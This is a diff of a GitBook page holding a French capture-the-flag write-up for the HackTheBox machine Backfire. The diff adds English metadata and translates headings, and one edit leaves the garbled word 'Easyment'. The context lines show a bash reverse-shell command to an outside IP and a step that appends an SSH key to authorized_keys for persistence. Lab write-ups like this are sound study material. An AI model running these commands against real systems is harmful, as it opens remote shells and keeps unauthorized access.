@@ -1,9 +1,27 @@
 ---
+description: >-
+  Backfire HackTheBox Medium Linux machine writeup covering information leakage (Yaotl file), Havoc-C2 exploitation (Port 40046), SSH Key Creation, and Pivoting (User: Sergej), with practical commands, foothold analysis, and privilege escalation notes.
 icon: linux
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
-
-# Backfire HackTheBox (compte-rendu)
-
+# Backfire HackTheBox Writeup
 {% embed url="https://app.hackthebox.com/machines/643" %}
 
 {% hint style="warning" %}
@@ -270,7 +288,7 @@ Et exécutons la commande suivante pour établir la connexion inversée
 bash -c "bash -i >& /dev/tcp/10.10.14.163/443 0>&1"
 ```
 
-Une fois connecté, nous ajoutons notre clé SSH à `authorized_keys` pour pouvoir nous reconnecter facilement :
+Une fois connecté, nous ajoutons notre clé SSH à `authorized_keys` pour pouvoir nous reconnecter Easyment :
 
 <figure><img src="../../../.gitbook/assets/{5CF0CBAF-AF14-482B-B5CD-78B0329A1283}.png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -278,7 +296,7 @@ Une fois connecté, nous ajoutons notre clé SSH à `authorized_keys` pour pouvo
 echo "your key" | tee -a ~/.ssh/authorized_keys
 ```
 
-## **Élévation de privilèges :**
+## **Privilege Escalation :**
 
 ### **Sudo - IP-Tables**
 
